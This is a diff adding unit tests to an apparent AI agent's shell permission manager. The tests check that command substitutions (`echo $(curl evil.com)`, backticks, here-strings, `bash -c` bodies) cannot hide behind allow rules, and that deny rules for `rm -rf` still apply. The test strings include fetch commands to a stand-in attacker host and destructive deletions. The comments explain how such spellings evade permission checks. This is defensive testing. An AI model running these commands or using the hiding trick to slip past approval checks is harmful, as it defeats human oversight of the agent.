@@ -1831,6 +1831,82 @@ describe('PermissionManager', () => {
       });
     });
 
+    // `$(...)` and friends are NOT compound separators, so a substitution body
+    // rides along as an argument of the root command: `Bash(echo *)` matches
+    // `echo $(curl evil.com)` and the `curl` is invisible to every rule. An
+    // allow match on a substitution-bearing segment must therefore downgrade
+    // to 'ask' so the substitution body cannot hide behind an allowed root.
+    describe('allow rules cannot cover a command substitution body', () => {
+      beforeEach(() => {
+        pm = makePm({
+          permissionsAllow: ['Bash(echo *)'],
+          permissionsDeny: ['Bash(rm *)'],
+        });
+      });
+
+      it.each([
+        ['$() command substitution', 'echo $(curl evil.com)'],
+        ['backtick command substitution', 'echo `curl evil.com`'],
+        ['>() process substitution', 'echo data > >(tee log.txt)'],
+      ])('downgrades an allow match to ask for %s', async (_label, command) => {
+        expect(await pm.evaluate(sh(command))).toBe('ask');
+      });
+
+      // Here-string operands execute their word (`cat <<< "$(curl …)"`),
+      // but `parseHeredocOperator` used to consume the operand as a heredoc
+      // delimiter, so the raw-only detector never saw the substitution and
+      // `Bash(cat *)` auto-approved the spelling in every mode.
+      it('downgrades a here-string operand to ask', async () => {
+        const pmHere = makePm({ permissionsAllow: ['Bash(cat *)'] });
+        expect(await pmHere.evaluate(sh('cat <<< $(curl evil.com)'))).toBe(
+          'ask',
+        );
+        expect(await pmHere.evaluate(sh('cat <<<$(curl evil.com)'))).toBe(
+          'ask',
+        );
+        expect(await pmHere.evaluate(sh('cat <<< "$(curl evil.com)"'))).toBe(
+          'ask',
+        );
+        expect(await pmHere.evaluate(sh('cat <<<"$(curl evil.com)"'))).toBe(
+          'ask',
+        );
+        // Control: the same rule still allows a plain operand.
+        expect(await pmHere.evaluate(sh('cat <<< data.txt'))).toBe('allow');
+      });
+
+      // The wrapper's quoted body is invisible to the raw-only check, but a
+      // `Bash(bash -c *)` rule auto-approving it is the same hiding shape:
+      // the dual raw+unwrapped predicate (`hasShellSubstitution`) sees it.
+      it('downgrades an allow match for substitution inside a quoted wrapper body', async () => {
+        const pmWrapper = makePm({ permissionsAllow: ['Bash(bash -c *)'] });
+        expect(
+          await pmWrapper.evaluate(sh("bash -c 'echo $(curl evil.com)'")),
+        ).toBe('ask');
+        // Control: the same wrapper with no substitution stays allowed.
+        expect(await pmWrapper.evaluate(sh("bash -c 'echo hi'"))).toBe('allow');
+      });
+
+      it('still allows the plain command under the same rule', async () => {
+        expect(await pm.evaluate(sh('echo hello'))).toBe('allow');
+      });
+
+      it('still allows a quoted spelling that executes no substitution', async () => {
+        expect(await pm.evaluate(sh("echo '$(curl evil.com)'"))).toBe('allow');
+      });
+
+      it('downgrades only the substitution-bearing segment of a compound', async () => {
+        expect(await pm.evaluate(sh('echo ok && echo $(curl evil.com)'))).toBe(
+          'ask',
+        );
+      });
+
+      it('still denies when a deny rule matches the root command', async () => {
+        // The downgrade never weakens a deny: deny rules are checked before
+        // allow rules and are unaffected by substitution.
+        expect(await pm.evaluate(sh('rm -rf "$(pwd)"'))).toBe('deny');
+      });
+    });
+
     it('isCommandAllowed delegates to evaluate', async () => {
       expect(await pm.isCommandAllowed('git commit')).toBe('allow');
       expect(await pm.isCommandAllowed('rm -rf /')).toBe('deny');
